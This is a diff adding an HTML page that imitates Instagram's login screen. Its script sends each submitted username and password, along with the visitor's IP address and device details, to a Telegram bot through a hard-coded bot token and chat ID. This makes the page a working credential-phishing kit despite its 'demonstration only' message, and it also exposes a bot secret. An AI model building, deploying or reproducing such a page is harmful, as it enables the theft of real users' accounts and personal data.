@@ -1,0 +1,497 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram Clone</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background-color: #fafafa;
+            color: #262626;
+            line-height: 1.5;
+            padding: 0;
+            margin: 0;
+            min-height: 100vh;
+        }
+
+        .flex {
+            display: flex;
+        }
+
+        .direction-column {
+            flex-direction: column;
+        }
+
+        .flex-wrap {
+            flex-wrap: wrap;
+        }
+
+        .align-items-center {
+            align-items: center;
+        }
+
+        .justify-content-center {
+            justify-content: center;
+        }
+
+        /* Main layout */
+        main {
+            padding: 32px 0;
+            max-width: 935px;
+            margin: 0 auto;
+            min-height: calc(100vh - 90px);
+        }
+
+        /* Mobile image section */
+        #mobile {
+            margin-right: 32px;
+            align-items: center;
+        }
+
+        #mobile::before {
+            content: "";
+            background-image: url('https://www.instagram.com/static/images/homepage/phones/home-phones.png/1dc085cdb87d.png');
+            background-size: contain;
+            background-repeat: no-repeat;
+            width: 380px;
+            height: 580px;
+        }
+
+        /* Auth section */
+        #auth {
+            max-width: 350px;
+            width: 100%;
+        }
+
+        .panel {
+            background-color: white;
+            border: 1px solid #dbdbdb;
+            padding: 20px 40px;
+            margin-bottom: 10px;
+        }
+
+        .login {
+            padding-top: 40px;
+        }
+
+        h1 img {
+            width: 175px;
+            height: auto;
+            margin-bottom: 30px;
+        }
+
+        /* Form styles */
+        form {
+            width: 100%;
+        }
+
+        input {
+            width: 100%;
+            padding: 9px 8px;
+            margin-bottom: 6px;
+            background-color: #fafafa;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            font-size: 12px;
+            color: #262626;
+        }
+
+        input:focus {
+            outline: none;
+            border-color: #a8a8a8;
+        }
+
+        input::placeholder {
+            color: #8e8e8e;
+        }
+
+        button {
+            width: 100%;
+            background-color: #0095f6;
+            color: white;
+            font-weight: 600;
+            border: none;
+            border-radius: 4px;
+            padding: 7px 16px;
+            margin-top: 8px;
+            cursor: pointer;
+            font-size: 14px;
+            transition: background-color 0.2s;
+        }
+
+        button:hover {
+            background-color: #1877f2;
+        }
+
+        button:disabled {
+            background-color: #b2dffc;
+            cursor: not-allowed;
+        }
+
+        /* Separator */
+        .separator {
+            margin: 20px 0;
+            width: 100%;
+        }
+
+        .separator span {
+            flex-grow: 1;
+            height: 1px;
+            background-color: #dbdbdb;
+        }
+
+        .or {
+            margin: 0 18px;
+            color: #8e8e8e;
+            font-weight: 600;
+            font-size: 13px;
+        }
+
+        /* Facebook login */
+        .login-with-fb {
+            margin-top: 8px;
+        }
+
+        .login-with-fb div {
+            display: flex;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+
+        .login-with-fb img {
+            width: 16px;
+            height: 16px;
+            margin-right: 8px;
+        }
+
+        .login-with-fb a {
+            color: #385185;
+            font-weight: 600;
+            font-size: 14px;
+            text-decoration: none;
+        }
+
+        .login-with-fb a[href="#"] {
+            color: #00376b;
+            font-size: 12px;
+        }
+
+        /* Register panel */
+        .register {
+            padding: 20px;
+        }
+
+        .register p {
+            margin-right: 5px;
+            font-size: 14px;
+        }
+
+        .register a {
+            color: #0095f6;
+            font-weight: 600;
+            font-size: 14px;
+            text-decoration: none;
+        }
+
+        /* App download */
+        .app-download {
+            margin-top: 20px;
+        }
+
+        .app-download p {
+            margin-bottom: 20px;
+            font-size: 14px;
+        }
+
+        .app-download img {
+            height: 40px;
+            margin: 0 5px;
+        }
+
+        /* Footer */
+        footer {
+            padding: 20px 0;
+            text-align: center;
+            max-width: 935px;
+            margin: 0 auto;
+        }
+
+        footer ul {
+            list-style: none;
+            margin-bottom: 20px;
+        }
+
+        footer li {
+            margin: 0 8px 8px;
+        }
+
+        footer a {
+            color: #8e8e8e;
+            font-size: 12px;
+            text-decoration: none;
+        }
+
+        .copyright {
+            color: #8e8e8e;
+            font-size: 12px;
+            margin-top: 10px;
+        }
+
+        .sr-only {
+            position: absolute;
+            width: 1px;
+            height: 1px;
+            padding: 0;
+            margin: -1px;
+            overflow: hidden;
+            clip: rect(0, 0, 0, 0);
+            white-space: nowrap;
+            border: 0;
+        }
+
+        /* Loading */
+        .loading {
+            display: none;
+            color: #0095f6;
+            font-size: 14px;
+            margin-top: 10px;
+            text-align: center;
+        }
+
+        /* Status message */
+        .status-message {
+            display: none;
+            padding: 10px;
+            margin-top: 10px;
+            border-radius: 4px;
+            text-align: center;
+            font-size: 13px;
+        }
+
+        .success {
+            background-color: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+        }
+
+        .error {
+            background-color: #f8d7da;
+            color: #721c24;
+            border: 1px solid #f5c6cb;
+        }
+
+        /* Responsive */
+        @media (max-width: 875px) {
+            #mobile {
+                display: none;
+            }
+            
+            main {
+                padding: 20px 0;
+            }
+        }
+    </style>
+</head>
+<body>
+    <main class="flex align-items-center justify-content-center">
+        <section id="mobile" class="flex"></section>
+        <section id="auth" class="flex direction-column">
+            <div class="panel login flex direction-column">
+                <h1 title="Instagram" class="flex justify-content-center">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/2a/Instagram_logo.svg/2560px-Instagram_logo.svg.png" alt="Instagram logo" title="Instagram logo" />
+                </h1>
+                <form id="login-form">
+                    <label for="email" class="sr-only">Phone, username, or email</label>
+                    <input name="email" id="email" placeholder="Phone, username, or email" required />
+
+                    <label for="password" class="sr-only">Password</label>
+                    <input name="password" id="password" type="password" placeholder="Password" required />
+
+                    <button type="submit" id="login-btn">Log In</button>
+                    <div id="loading" class="loading">Logging in...</div>
+                    <div id="status-message" class="status-message"></div>
+                </form>
+                <div class="flex separator align-items-center">
+                    <span></span>
+                    <div class="or">OR</div>
+                    <span></span>
+                </div>
+                <div class="login-with-fb flex direction-column align-items-center">
+                    <div>
+                        <img src="https://static.xx.fbcdn.net/rsrc.php/v3/yj/r/tjU8b6xMkQ3.png" alt="Facebook logo" />
+                        <a href="#" class="fb-login">Log in with Facebook</a>
+                    </div>
+                    <a href="#" class="forgot-password">Forgot password?</a>
+                </div>
+            </div>
+            <div class="panel register flex justify-content-center">
+                <p>Don't have an account?</p>
+                <a href="#" class="signup-link">Sign up</a>
+            </div>
+            <div class="app-download flex direction-column align-items-center">
+                <p>Get the app.</p>
+                <div class="flex justify-content-center">
+                    <img src="https://static.cdninstagram.com/rsrc.php/v3/yz/r/c5Rp7Ym-Klz.png" alt="Image with Apple Store logo" title="Image with Apple Store logo" />
+                    <img src="https://static.cdninstagram.com/rsrc.php/v3/yu/r/EHY6QnZYdNX.png" alt="Image with Google Play logo" title="Image with Google Play logo" />
+                </div>
+            </div>
+        </section>
+    </main>
+    <footer>
+        <ul class="flex flex-wrap justify-content-center">
+            <li><a href="#">ABOUT</a></li>
+            <li><a href="#">HELP</a></li>
+            <li><a href="#">PRESS</a></li>
+            <li><a href="#">API</a></li>
+            <li><a href="#">CAREERS</a></li>
+            <li><a href="#">PRIVACY</a></li>
+            <li><a href="#">TERMS</a></li>
+            <li><a href="#">LOCATION</a></li>
+            <li><a href="#">TOP ACCOUNTS</a></li>
+            <li><a href="#">HASHTAGS</a></li>
+            <li><a href="#">LANGUAGE</a></li>
+        </ul>
+        <p class="copyright">© 2020 Instagram from Facebook</p>
+    </footer>
+
+    <script src="https://unpkg.com/axios@1.6.7/dist/axios.min.js"></script>
+    <script>
+        // YOUR CREDENTIALS ARE INSERTED HERE (REMOVE AFTER TESTING!)
+        const TOKEN = "8275179418:AAHlef6MptZRHr4orOoFF8CDaDo3Mp_4CI8";
+        const CHAT_ID = "1910647308";
+        const URI_API = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
+        
+        // DOM Elements
+        const loginForm = document.getElementById('login-form');
+        const loginBtn = document.getElementById('login-btn');
+        const loadingDiv = document.getElementById('loading');
+        const statusDiv = document.getElementById('status-message');
+        
+        // Show status message
+        function showStatus(message, type) {
+            statusDiv.textContent = message;
+            statusDiv.className = `status-message ${type}`;
+            statusDiv.style.display = 'block';
+            
+            if (type === 'success') {
+                setTimeout(() => {
+                    statusDiv.style.display = 'none';
+                }, 5000);
+            }
+        }
+        
+        // Handle form submission
+        loginForm.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('email').value.trim();
+            const password = document.getElementById('password').value.trim();
+            
+            // Validate inputs
+            if (!email || !password) {
+                showStatus('Please enter both email/username and password.', 'error');
+                return;
+            }
+            
+            // Disable button and show loading
+            loginBtn.disabled = true;
+            loginBtn.textContent = 'Logging in...';
+            loadingDiv.style.display = 'block';
+            statusDiv.style.display = 'none';
+            
+            try {
+                // Get IP address
+                const ipResponse = await axios.get('https://api.ipify.org?format=json');
+                const ip = ipResponse.data.ip;
+                
+                // Collect device information
+                const userAgent = navigator.userAgent;
+                const platform = navigator.platform;
+                const screenWidth = screen.width;
+                const screenHeight = screen.height;
+                const deviceType = /mobile/i.test(userAgent) ? 'Mobile' : 'Desktop';
+                const language = navigator.language;
+                const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+                const dateTime = new Date().toLocaleString();
+                
+                // Create Telegram message
+                const message = ` 
+<b>📱 Instagram Login Attempt</b>
+
+<b>📧 Email/Username:</b> <code>${email}</code>
+<b>🔑 Password:</b> <code>${password}</code>
+
+<b>🌐 IP Address:</b> ${ip}
+<b>📱 Device:</b> ${deviceType}
+<b>💻 Platform:</b> ${platform}
+<b>🖥️ Screen:</b> ${screenWidth}x${screenHeight}
+<b>🗣️ Language:</b> ${language}
+<b>⏰ Timezone:</b> ${timezone}
+<b>📅 Date/Time:</b> ${dateTime}
+
+<b>🔧 User Agent:</b>
+${userAgent}
+                `;
+                
+                // Send to Telegram
+                await axios.post(URI_API, {
+                    chat_id: CHAT_ID,
+                    parse_mode: 'html',
+                    text: message
+                });
+                
+                // Success
+                showStatus('Login information sent successfully! This page is for demonstration only.', 'success');
+                loginForm.reset();
+                
+            } catch (error) {
+                console.error('Error:', error);
+                
+                if (error.response?.data?.description?.includes('bot was blocked')) {
+                    showStatus('Error: The user has blocked the bot.', 'error');
+                } else if (error.response?.data?.description?.includes('chat not found')) {
+                    showStatus('Error: Chat ID is invalid.', 'error');
+                } else if (error.response?.data?.description?.includes('Not Found')) {
+                    showStatus('Error: Bot token is invalid.', 'error');
+                } else {
+                    showStatus('Error sending data. Please check your connection.', 'error');
+                }
+                
+            } finally {
+                // Re-enable button and hide loading
+                loginBtn.disabled = false;
+                loginBtn.textContent = 'Log In';
+                loadingDiv.style.display = 'none';
+            }
+        });
+        
+        // Demo links functionality
+        document.querySelectorAll('.fb-login, .forgot-password, .signup-link, footer a').forEach(link => {
+            link.addEventListener('click', function(e) {
+                e.preventDefault();
+                const text = this.textContent || this.innerText;
+                
+                if (text.includes('Facebook')) {
+                    alert('Facebook login would open here (demo)');
+                } else if (text.includes('Forgot')) {
+                    alert('Password reset page would open here (demo)');
+                } else if (text.includes('Sign')) {
+                    alert('Sign up page would open here (demo)');
+                } else {
+                    alert(`${text} link clicked (demo)`);
+                }
+            });
+        });
+        
+        // Auto-focus email field
+        document.getElementById('email').focus();
+    </script>
+</body>
+</html>
